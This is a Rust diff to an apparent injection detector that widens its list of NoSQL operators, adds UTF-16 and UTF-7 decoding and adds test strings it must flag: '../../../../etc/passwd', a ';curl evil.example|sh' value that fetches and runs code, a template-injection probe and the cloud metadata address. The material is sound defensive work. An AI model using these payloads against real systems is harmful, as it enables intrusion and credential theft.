@@ -37,7 +37,7 @@ const SMALLEST_PAGE: usize = 48;
 const SHORT: usize = 24;
 
 /// What a database of documents reads as a condition and not as the name of a field: `password[$ne]=`. It takes them only in this case.
-const OPERATORS: [&[u8]; 21] = [
+const OPERATORS: [&[u8]; 24] = [
     b"accumulator",
     b"and",
     b"elemMatch",
@@ -46,10 +46,12 @@ const OPERATORS: [&[u8]; 21] = [
     b"expr",
     b"func",
     b"function",
+    b"graphLookup",
     b"gt",
     b"gte",
     b"in",
     b"jsonSchema",
+    b"lookup",
     b"lt",
     b"lte",
     b"ne",
@@ -58,6 +60,7 @@ const OPERATORS: [&[u8]; 21] = [
     b"not",
     b"or",
     b"regex",
+    b"unionWith",
     b"where",
 ];
 
@@ -150,14 +153,17 @@ impl Kinds {
     }
 
     /// What counts in a text of one line that may be a file. A script or a page is one, but nobody sends a file that changes a query from within or
-    /// leads out of a folder: that is the name or number of a record, as interfaces for GraphQL write it. Nor is `<script>alert(1)</script>` a file.
+    /// leads out of a folder: that is the name or number of a record, as interfaces for GraphQL write it. Nor is `<script>alert(1)</script>` a file, or
+    /// `;id`. A short one may be a script in PHP or for a shell.
     fn of_file(self, text: &[u8]) -> Self {
         let first = text.trim_ascii_start().split(|c| !c.is_ascii_alphabetic()).next().unwrap_or_default();
+        if text.len() < SMALLEST_PAGE {
+            let all = self.without(Kind::Php);
+            return if first.is_empty() { all } else { all.without(Kind::Command) };
+        }
         let is_script = STATEMENTS.iter().any(|word| first.eq_ignore_ascii_case(word.as_bytes()));
-        let counting = [Kind::File, Kind::Sql, Kind::Condition, Kind::Question, Kind::Header]
-            .into_iter()
-            .filter(|kind| !is_script || *kind == Kind::File)
-            .chain((text.len() < SMALLEST_PAGE).then_some(Kind::Page));
+        let counting = [Kind::File, Kind::Sql, Kind::Condition, Kind::Question, Kind::Header];
+        let counting = counting.into_iter().filter(|kind| !is_script || *kind == Kind::File);
         Self(self.0 & counting.fold(Self::default(), Self::with).0)
     }
 
@@ -203,7 +209,7 @@ const READERS: [Reader; 12] = [
         surely_runs: page::surely_runs,
     },
     Reader { finds: Kind::Php, is_late: true, needs: ByteSet::of(b"<[{(=`$"), runs: code::in_php, surely_runs: code::surely_in_php },
-    Reader { finds: Kind::Template, is_late: true, needs: ByteSet::of(b"{<["), runs: code::in_template, surely_runs: code::in_template },
+    Reader { finds: Kind::Template, is_late: true, needs: ByteSet::of(b"{<[@#"), runs: code::in_template, surely_runs: code::in_template },
     Reader {
         finds: Kind::Address,
         is_late: true,
@@ -487,8 +493,12 @@ fn any_text(text: &[u8], inside: Inside, is_one: &mut dyn FnMut(&[u8], Role) -> 
         }
         if depth < DEEPEST {
             let plain = nested::of_escapes(&text).into_iter().chain(nested::of_tildes(&text)).chain(nested::of_disguise(&text));
-            let plain = plain.chain(nested::of_pieces(&text));
+            let plain = plain.chain(nested::of_pieces(&text)).chain(nested::of_utf16(&text)).chain(nested::of_utf7(&text));
             if plain.chain(nested::of_document(&text)).any(|text| any_text(&text, deeper, is_one)) {
+                return true;
+            }
+            let value = nested::of_address(&text).or_else(|| nested::of_name(&text)).filter(|_| n == 0);
+            if value.is_some_and(|text| any_text(text, deeper, is_one)) {
                 return true;
             }
         }
@@ -1100,6 +1110,9 @@ mod tests {
             "../../../../etc/passwd",
             "a:2.5.13.18:=1",
             "\r\nV100 CAPABILITY\r\n",
+            ";curl evil.example|sh",
+            "{{config.items()}}",
+            "http://169.254.169.254/latest/meta-data/",
         ] {
             assert!(!search(&sure, &packed(text), true).0.is_empty(), "{text}");
         }
